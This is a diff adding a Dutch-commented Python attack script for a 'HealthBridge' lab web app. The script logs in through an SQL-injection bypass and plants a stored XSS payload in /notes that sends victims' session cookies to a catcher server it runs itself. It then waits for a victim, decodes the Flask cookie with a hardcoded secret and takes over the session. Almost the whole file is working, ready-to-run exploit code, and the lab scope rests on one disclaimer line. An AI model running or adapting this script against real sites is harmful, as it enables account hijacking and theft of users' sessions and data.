@@ -1,0 +1,186 @@
+#!/usr/bin/env python3
+"""
+live_capture.py — Live XSS session capture (HealthBridge-lab)
+=============================================================
+Plant de XSS-payload, en WACHT vervolgens tot een echt slachtoffer inlogt en
+/notes opent. Zodra diens session-cookie binnenkomt, logt de aanvaller er
+automatisch mee in en toont als wie.
+
+Stappen:
+  1. Start de cookie-catcher (aanvallersserver) en laat hem luisteren.
+  2. Plant de stored-XSS payload via /notes (aanvaller logt in via SQLi-bypass).
+  3. WACHT — nu log jij in een browser in als een slachtoffer en open "Berichten".
+  4. De cookie wordt opgevangen -> aanvaller neemt de sessie automatisch over.
+
+Alleen voor de eigen, geautoriseerde HealthBridge-labomgeving.
+
+Gebruik:
+  python live_capture.py --url http://localhost:8080
+  python live_capture.py --url http://localhost:8080 --catcher-host 192.168.1.50
+  python live_capture.py --url http://localhost:8080 --no-plant   # payload staat al
+"""
+import argparse
+import threading
+import time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import urlparse, parse_qs
+
+import requests
+
+try:
+    from flask import Flask
+    from flask.sessions import SecureCookieSessionInterface
+    HAVE_FLASK = True
+except ImportError:
+    HAVE_FLASK = False
+
+
+class _C:
+    R = "\033[91m"; G = "\033[92m"; Y = "\033[93m"; C = "\033[96m"; DIM = "\033[2m"; X = "\033[0m"
+
+
+# --------------------------------------------------------------------------- #
+#  Cookie-catcher (aanvallersserver)
+# --------------------------------------------------------------------------- #
+CAPTURED: list[tuple[str, str]] = []          # (client_ip, cookie)
+HIT = threading.Event()
+
+
+class Catch(BaseHTTPRequestHandler):
+    def do_GET(self):
+        q = parse_qs(urlparse(self.path).query)
+        cookie = (q.get("c") or q.get("cookie") or [""])[0]
+        if cookie:
+            CAPTURED.append((self.client_address[0], cookie))
+            HIT.set()
+        self.send_response(200)
+        self.send_header("Content-Type", "image/gif")
+        self.end_headers()
+        self.wfile.write(b"GIF89a")
+
+    def log_message(self, *a):
+        pass
+
+
+def start_catcher(port: int) -> ThreadingHTTPServer:
+    srv = ThreadingHTTPServer(("0.0.0.0", port), Catch)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return srv
+
+
+# --------------------------------------------------------------------------- #
+def decode_cookie(secret: str, value: str):
+    if not HAVE_FLASK:
+        return None
+    app = Flask(__name__)
+    app.secret_key = secret
+    try:
+        return SecureCookieSessionInterface().get_signing_serializer(app).loads(value)
+    except Exception:
+        return None
+
+
+def session_value(raw: str) -> str:
+    """Haal de 'session'-waarde uit een document.cookie-string."""
+    for part in raw.split(";"):
+        part = part.strip()
+        if part.startswith("session="):
+            return part[len("session="):]
+    return raw.strip()
+
+
+def plant_payload(base: str, catcher_url: str, user: str, pwd: str) -> bool:
+    atk = requests.Session()
+    atk.post(f"{base}/login", data={"username": user, "password": pwd}, timeout=20)
+    payload = (f'<script>new Image().src="{catcher_url}?c="'
+               f'+encodeURIComponent(document.cookie);</script>')
+    r = atk.post(f"{base}/notes", data={"content": payload}, timeout=20)
+    ok = r.status_code in (200, 302)
+    print(f"{_C.C}[2]{_C.X} XSS-payload geplant via /notes")
+    print(f"    {_C.DIM}{payload}{_C.X}")
+    return ok
+
+
+def hijack(base: str, cookie_value: str) -> tuple[bool, str]:
+    s = requests.Session()
+    s.cookies.set("session", cookie_value)
+    r = s.get(f"{base}/dashboard", allow_redirects=False, timeout=20)
+    ok = r.status_code == 200 and "Welkom terug," in r.text
+    who = r.text.split("Welkom terug,", 1)[1].split("<", 1)[0].strip() if ok else "-"
+    return ok, who
+
+
+def main():
+    ap = argparse.ArgumentParser(description="Live XSS session capture")
+    ap.add_argument("--url", default="http://localhost:8080")
+    ap.add_argument("--catcher-host", default="localhost",
+                    help="host die het SLACHTOFFER kan bereiken (payload-doel)")
+    ap.add_argument("--catcher-port", type=int, default=9000)
+    ap.add_argument("--attacker", default="admin' --", help="aanvaller-login (SQLi-bypass)")
+    ap.add_argument("--attacker-pass", default="x")
+    ap.add_argument("--secret", default="healthbridge2024")
+    ap.add_argument("--no-plant", action="store_true", help="payload niet opnieuw plaatsen")
+    ap.add_argument("--timeout", type=int, default=0, help="max. wachttijd in sec (0 = oneindig)")
+    ap.add_argument("--keep", action="store_true", help="blijf luisteren na eerste vangst")
+    a = ap.parse_args()
+    base = a.url.rstrip("/")
+    catcher_url = f"http://{a.catcher_host}:{a.catcher_port}/steal"
+
+    print(f"\n{_C.C}=== Live XSS session capture — {base} ==={_C.X}\n")
+    start_catcher(a.catcher_port)
+    print(f"{_C.C}[1]{_C.X} Catcher luistert op 0.0.0.0:{a.catcher_port} "
+          f"(payload-doel: {catcher_url})")
+
+    if not a.no_plant:
+        if not plant_payload(base, catcher_url, a.attacker, a.attacker_pass):
+            print(f"{_C.R}[-] Kon payload niet plaatsen — controleer de app.{_C.X}")
+            return 2
+
+    print(f"\n{_C.Y}[3] WACHTEN...{_C.X} Log nu in een browser in als een slachtoffer "
+          f"en open 'Berichten' (/notes).")
+    print(f"    {_C.DIM}(Ctrl+C om te stoppen){_C.X}\n")
+
+    seen = 0
+    done: set[str] = set()
+    start = time.time()
+    try:
+        while True:
+            got = HIT.wait(timeout=2)
+            if not got:
+                waited = int(time.time() - start)
+                print(f"\r    {_C.DIM}wachten op login... ({waited}s){_C.X}", end="", flush=True)
+                if a.timeout and waited >= a.timeout:
+                    print(f"\n{_C.Y}[-] Time-out bereikt, geen cookie opgevangen.{_C.X}")
+                    return 1
+                continue
+            HIT.clear()
+            new_hijack = False
+            while seen < len(CAPTURED):
+                ip, raw = CAPTURED[seen]; seen += 1
+                val = session_value(raw)
+                if val in done:          # zelfde cookie al verwerkt -> overslaan
+                    continue
+                done.add(val)
+                new_hijack = True
+                info = decode_cookie(a.secret, val)
+                print(f"\n{_C.G}[+] COOKIE OPGEVANGEN{_C.X} van {ip}")
+                print(f"    session = {val}")
+                if info:
+                    print(f"    inhoud  = {info}")
+                ok, who = hijack(base, val)
+                if ok:
+                    print(f"    {_C.G}[+] SESSIE OVERGENOMEN — ingelogd als '{who}' "
+                          f"zonder wachtwoord.{_C.X}")
+                else:
+                    print(f"    {_C.Y}[-] Cookie niet (meer) geldig.{_C.X}")
+            if new_hijack and not a.keep:
+                print(f"\n{_C.C}[*] Klaar.{_C.X}  (gebruik --keep om te blijven luisteren)")
+                return 0
+    except KeyboardInterrupt:
+        print(f"\n{_C.C}[*] Gestopt.{_C.X}")
+        return 0
+
+
+if __name__ == "__main__":
+    import sys
+    sys.exit(main())
